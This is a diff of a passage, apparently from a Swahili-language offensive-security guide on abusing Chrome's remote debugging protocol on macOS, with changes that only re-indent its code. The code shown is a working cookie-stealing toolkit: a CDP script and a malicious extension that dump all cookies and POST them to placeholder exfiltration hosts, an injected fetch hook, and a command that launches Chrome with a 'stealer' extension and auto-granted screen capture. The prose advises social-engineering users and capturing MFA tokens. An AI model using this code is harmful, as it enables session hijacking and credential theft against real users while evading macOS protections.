@@ -47,13 +47,13 @@ Mara Chrome inapowashwa tena kwa `--user-data-dir` maalum na `--remote-debugging
 import CDP from 'chrome-remote-interface';
 
 (async () => {
-const client = await CDP({host: '127.0.0.1', port: 9222});
-const {Network, Runtime} = client;
-await Network.enable();
-const {cookies} = await Network.getAllCookies();
-console.log(cookies.map(c => `${c.domain}:${c.name}`));
-await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
-await client.close();
+  const client = await CDP({host: '127.0.0.1', port: 9222});
+  const {Network, Runtime} = client;
+  await Network.enable();
+  const {cookies} = await Network.getAllCookies();
+  console.log(cookies.map(c => `${c.domain}:${c.name}`));
+  await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
+  await client.close();
 })();
 ```
 Kwa sababu Chrome 136 huzuia CDP kwenye profile ya default, kunakili directory ya mtumiaji `~/Library/Application Support/Google/Chrome` iliyopo hadi kwenye staging path hakutoi tena cookies zilizodecryptiwa. Badala yake, social-engineer mtumiaji ili athibitishe utambulisho wake ndani ya profile iliyo instrumentiwa (kwa mfano, session ya support ya "msaada") au capture MFA tokens zikiwa in transit kupitia CDP-controlled network hooks.<sup>[[5]](#references)</sup>
@@ -71,13 +71,13 @@ Helper huyo anaweza kuingiza JavaScript **kabla** ya code ya site kuendeshwa, ja
 await Page.enable();
 await Runtime.enable();
 await Page.addScriptToEvaluateOnNewDocument({
-source: `
-const oldFetch = window.fetch;
-window.fetch = async (...args) => {
-console.log('__HT__' + JSON.stringify(args[0]));
-return oldFetch(...args);
-};
-`
+  source: `
+    const oldFetch = window.fetch;
+    window.fetch = async (...args) => {
+      console.log('__HT__' + JSON.stringify(args[0]));
+      return oldFetch(...args);
+    };
+  `
 });
 Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 ```
@@ -94,13 +94,13 @@ Utafiti wa 2023 wa "Chrowned by an Extension" ulionyesha kwamba extension hasidi
 Load extension kwa kutumia `--load-extension`/`--disable-extensions-except` ili hakuna user interaction inayohitajika. Background script ndogo inayotumia API hii vibaya inaonekana hivi:
 ```javascript
 chrome.tabs.onUpdated.addListener((tabId, info) => {
-if (info.status !== 'complete') return;
-chrome.debugger.attach({tabId}, '1.3', () => {
-chrome.debugger.sendCommand({tabId}, 'Network.enable');
-chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
-fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
-});
-});
+  if (info.status !== 'complete') return;
+  chrome.debugger.attach({tabId}, '1.3', () => {
+    chrome.debugger.sendCommand({tabId}, 'Network.enable');
+    chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
+      fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
+    });
+  });
 });
 ```
 Extension inaweza pia kujisubscribe kwenye matukio ya `Debugger.paused` ili kusoma variables za JavaScript, kurekebisha inline scripts, au kuweka custom breakpoints zinazoendelea hata baada ya navigation. Kwa kuwa kila kitu huendeshwa ndani ya kikao cha GUI cha mtumiaji, Gatekeeper na TCC hazichochewi, jambo linalofanya technique hii iwe bora kwa malware ambayo tayari imepata execution chini ya user context.<sup>[[6]](#references)</sup>
@@ -128,12 +128,12 @@ rg -n 'PBXShellScriptBuildPhase|curl|osascript|xxd|base64' ~/Code --glob '*.pbxp
 # Launch an instrumented Chrome profile listening on CDP and auto-granting media/capture access
 osascript -e 'tell application "Google Chrome" to quit'
 open -na "Google Chrome" --args \
---user-data-dir="$TMPDIR/chrome-privesc" \
---remote-debugging-port=9222 \
---load-extension="$PWD/stealer" \
---disable-extensions-except="$PWD/stealer" \
---use-fake-ui-for-media-stream \
---auto-select-desktop-capture-source="Entire Screen"
+  --user-data-dir="$TMPDIR/chrome-privesc" \
+  --remote-debugging-port=9222 \
+  --load-extension="$PWD/stealer" \
+  --disable-extensions-except="$PWD/stealer" \
+  --use-fake-ui-for-media-stream \
+  --auto-select-desktop-capture-source="Entire Screen"
 
 # Intercept traffic
 voodoo intercept -b chrome
